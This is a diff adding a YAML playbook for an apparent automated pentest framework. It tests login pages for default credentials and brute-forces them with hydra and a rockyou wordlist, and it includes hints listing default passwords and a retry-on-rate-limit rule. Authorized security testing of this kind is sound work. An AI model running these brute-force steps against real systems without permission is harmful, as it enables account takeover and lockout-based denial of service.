@@ -1,0 +1,52 @@
+name: broken_auth_test
+version: "1.0"
+description: "Test for broken authentication via default credentials and brute-force attacks"
+author: SABER Team
+tags: [web, authentication, brute-force, credentials, owasp-top10]
+keywords: [broken authentication, default credentials, brute force, login bypass, credential stuffing]
+phase: EXPLOIT
+modes: [PENTEST, BUG_BOUNTY]
+
+inputs:
+  - name: target
+    description: Target URL.
+    required: true
+
+tools:
+  - hydra
+  - httpx
+
+steps:
+  - id: step_1
+    description: "Probe the login endpoint to identify form fields and response behavior"
+    tool: httpx
+    action: exec
+    args: "-u {{target}} -status-code -content-length -title -match-regex 'login|sign.in|username|password' -o /workspace/output/httpx_auth_recon.txt"
+    timeout: 60
+
+  - id: step_2
+    description: "Test common default credentials against the login form"
+    tool: hydra
+    action: exec
+    args: "-L /usr/share/wordlists/default-usernames.txt -P /usr/share/wordlists/default-passwords.txt {{target}} http-post-form '/login:username=^USER^&password=^PASS^:Invalid' -o /workspace/output/hydra_defaults.txt -t 10"
+    timeout: 180
+
+  - id: step_3
+    description: "Brute-force the login form with a targeted username and password wordlist"
+    tool: hydra
+    action: exec
+    args: "-l admin -P /usr/share/wordlists/rockyou-top1000.txt {{target}} http-post-form '/login:username=^USER^&password=^PASS^:Invalid' -o /workspace/output/hydra_bruteforce.txt -t 10"
+    timeout: 300
+
+thinking_hints:
+  - "Always check for account lockout mechanisms before brute-forcing to avoid DoS."
+  - "Test default credentials first: admin/admin, admin/password, root/root, test/test."
+  - "Check for rate limiting, CAPTCHA, and IP-based blocking that may hinder brute-force."
+
+fp_rules:
+  - pattern: "account locked"
+    action: verify
+  - pattern: "rate limited"
+    action: retry_with_delay
+  - pattern: "CAPTCHA detected"
+    action: mark_as_blocked
